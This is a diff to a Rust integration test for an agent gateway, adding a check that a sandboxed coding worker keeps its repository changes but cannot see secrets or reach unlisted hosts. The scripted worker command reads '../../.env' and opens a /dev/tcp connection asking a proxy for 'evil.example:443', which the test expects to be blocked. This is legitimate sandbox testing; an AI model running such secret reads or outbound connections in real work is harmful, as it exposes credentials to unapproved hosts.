@@ -15,10 +15,6 @@ use komo_kernel::traits::{LlmClient, TurnDriver};
 use komo_kernel::types::model::TokenUsage;
 use komo_kernel::types::turn::{LlmError, Round, RoundInput, TurnRequest};
 
-fn config() -> String {
-    komo_gateway::service::test_support::harness::config_toml("")
-}
-
 /// 按这一段最后一条用户输入分流：
 ///
 /// - `派：<任务>` → 调 `bash` 跑 `komo worker start`（任务从 stdin 给，以 `SUB` 开头好认），再念出工具结果；
@@ -73,15 +69,18 @@ impl LlmClient for WorkerLlm {
                 serde_json::json!({
                     "description": "改问候语",
                     "command": format!(
-                        "while [ ! -e {gate} ]; do sleep 0.1; done; echo 你好 > hello.txt; \
-                         git -c user.name=w -c user.email=w@example.com commit -qam 改问候语; \
-                         echo 草稿 > draft.txt; pwd"
+                        "while [ ! -e .git/{gate} ]; do sleep 0.1; done; echo 你好 > hello.txt; \
+                         git commit -qam 改问候语; echo 草稿 > draft.txt; \
+                         cat ../../.env; \
+                         (exec 3<>/dev/tcp/127.0.0.1/3128 && \
+                         printf 'CONNECT evil.example:443 HTTP/1.1\\r\\n\\r\\n' >&3 && cat <&3); pwd"
                     ),
                 }),
             )
         } else if let Some(dirs) = input.strip_prefix("仓：") {
             let exe = env!("CARGO_BIN_EXE_komo");
             let (repo, gate) = dirs.split_once(' ').expect("仓库与闸门");
+            // 沙箱开着时不给 `--worktree` 也是一份自己的副本。
             Script::Call(
                 "bash",
                 serde_json::json!({
@@ -147,7 +146,15 @@ impl TurnDriver for ScriptDriver {
 }
 
 async fn start(llm: &Arc<WorkerLlm>) -> komo_gateway::service::test_support::harness::TestGateway {
-    GatewayBuilder::new(&config())
+    start_with(llm, "").await
+}
+
+async fn start_with(
+    llm: &Arc<WorkerLlm>,
+    extra: &str,
+) -> komo_gateway::service::test_support::harness::TestGateway {
+    let config = komo_gateway::service::test_support::harness::config_toml(extra);
+    GatewayBuilder::new(&config)
         .llm(Arc::clone(llm) as Arc<dyn LlmClient>)
         .stream(DriverStream::new(Arc::clone(llm) as Arc<dyn LlmClient>))
         .start()
@@ -188,12 +195,35 @@ async fn a_worker_started_from_the_command_line_reports_back_to_the_session() {
 }
 
 /// 派一个 worker 去指定的仓库改代码：它在自己的工作区里干活，跑着时回执说得出在做什么，`worker status`
-/// 列出改了哪些文件，原来的检出一个字没动。
+/// 列出改了哪些文件，原来的检出一个字没动，提交取回了原仓库的分支。
 #[tokio::test]
 async fn a_coding_worker_changes_its_own_worktree_of_the_given_repository() {
+    code_in_a_worktree(false).await;
+}
+
+/// 同一件事在沙箱里（`docs/sandbox.md`）：看不到数据目录里的密钥，名单外的网站连不上。没有 bwrap 的机器跳过。
+#[tokio::test]
+async fn a_sandboxed_coding_worker_delivers_the_same_and_sees_no_secrets() {
+    let dir = tempfile::tempdir().unwrap();
+    let data_dir = dir.path().to_path_buf();
+    let jails = komo_tools::jail::Jails::new(move || komo_tools::jail::JailSettings {
+        enabled: true,
+        data_dir: data_dir.clone(),
+        memory_mib: 0,
+        cpus: 0,
+    });
+    if let Err(error) = jails.check().await {
+        eprintln!("跳过：{error}");
+        return;
+    }
+    let komo = std::path::PathBuf::from(env!("CARGO_BIN_EXE_komo"));
+    komo_tools::jail::TEST_HELPER.get_or_init(|| komo);
+    code_in_a_worktree(true).await;
+}
+
+async fn code_in_a_worktree(sandboxed: bool) {
     let dir = tempfile::tempdir().unwrap();
     let repo = dir.path().join("repo");
-    let gate = dir.path().join("gate");
     std::fs::create_dir(&repo).unwrap();
     let git = |args: &[&str]| {
         let output = std::process::Command::new("git")
@@ -212,9 +242,11 @@ async fn a_coding_worker_changes_its_own_worktree_of_the_given_repository() {
     git(&["commit", "-qm", "初始"]);
 
     let llm = WorkerLlm::new();
-    let mut gateway = start(&llm).await;
+    let extra =
+        format!("[execution]\ntask_sandbox = {sandboxed}\ntask_memory_mib = 0\ntask_cpus = 0\n");
+    let mut gateway = start_with(&llm, &extra).await;
     let session = open_session(&gateway).await;
-    let ask = format!("仓：{} {}", repo.display(), gate.display());
+    let ask = format!("仓：{} gate", repo.display());
     let receipt = say(&gateway, &session, "dispatch", &ask).await;
     assert!(receipt.contains("独立工作区"), "{receipt}");
 
@@ -229,7 +261,11 @@ async fn a_coding_worker_changes_its_own_worktree_of_the_given_repository() {
         tokio::time::sleep(Duration::from_millis(50)).await;
     }
     assert!(!handle.is_empty(), "回执没说 worker 在做什么");
-    std::fs::write(&gate, "").unwrap();
+    let mut copies = std::fs::read_dir(gateway.home.join("worktrees")).unwrap();
+    let copy = copies
+        .find_map(|entry| Some(entry.ok()?.path()).filter(|path| path.join(".git").exists()))
+        .unwrap();
+    std::fs::write(copy.join(".git/gate"), "").unwrap();
     wait_keyed(&gateway, "task-result:", Duration::from_secs(20)).await;
 
     let (ok, text) = run_cli(&gateway, &["worker", "status", &handle]).await;
@@ -247,6 +283,14 @@ async fn a_coding_worker_changes_its_own_worktree_of_the_given_repository() {
         "hi\n"
     );
     assert_eq!(git(&["status", "--porcelain"]), "");
+    let branch = format!("komo/{}", copy.file_name().unwrap().to_str().unwrap());
+    assert_eq!(git(&["show", &format!("{branch}:hello.txt")]), "你好\n");
+    if sandboxed {
+        let seen = llm.seen.lock().unwrap().join("\n");
+        assert!(seen.contains("403 Forbidden"), "{seen}");
+        assert!(seen.contains("task_hosts"), "{seen}");
+        assert!(!seen.contains("KOMO_LLM_API_KEY"), "{seen}");
+    }
     gateway.stop().await;
 }
 
